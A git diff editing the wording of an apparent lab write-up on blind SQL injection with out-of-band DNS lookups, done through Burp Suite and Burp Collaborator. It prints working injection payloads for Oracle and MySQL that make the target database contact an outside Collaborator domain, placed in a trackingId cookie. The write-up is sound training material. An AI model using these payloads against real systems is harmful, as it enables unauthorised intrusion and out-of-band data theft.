@@ -38,13 +38,13 @@ Use **Comments** field to remove the portion of the original query
 First, I chose `Gifts` category   
 In Burp Suite, I intercepted this HTTP request and sent it to Burp Repeater  
 ![Request](img/03-request.png)  
-The important parameter in this lab is the `trackingId` cookie
-In Burp Collaborator, I chose `Copy to clipboard` to copy the external system. The external system was  `929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com`  
+The important parameter in this lab is the `trackingId` cookie  
+In Burp Collaborator, I chose `Copy to clipboard` to copy the external domain. The external domain was:  `929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com`  
 ![External system](img/04-external-system.png)  
 
 ### 2. Using payload
-I did not know this lab's database management system, so I tried payload for each database management system  
-It was respectively:  
+I did not know this lab's database management system, so I tested payloads for different database management systems  
+The payloads were:  
 Oracle:  
 `'||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com/"> %remote;]>'),'/l') FROM dual)--`  
 Microsoft:  
@@ -54,13 +54,13 @@ PostgreSQL:
 MySQL:  
 `' (LOAD_FILE('\\\\929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com\\a')
 SELECT ... INTO OUTFILE '\\\\929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com\a')-- `  
-I respectively added these payload after the value of `trackingId`. I used `Ctrl+U` to decode the query. As the sample image below:  
+I respectively added these payloads after the value of `trackingId`. I used `Ctrl+U` to URL-decode the query. As the sample image below:  
 ![Add payload for DNS lookup](img/05-payload.png)  
 
 ### 3. Find DNS  
-After sending the request with Oracle payload, some **soure IP address** were retrieved.  
+After sending the request containing the Oracle payload, several DNS interactions were recorded in Burp Collaborator.   
 ![DNS lookup](img/06-dns-lookup.png)  
-This lab is vulnerable because these DNS could be used to find sensitive information of users  
+These interactions indicated that the target system had triggered DNS lookups to the Burp Collaborator domain.  
 I returned the lab, and the lab was solved  
 ![Lab-solved](img/07-lab-solved.png)
 
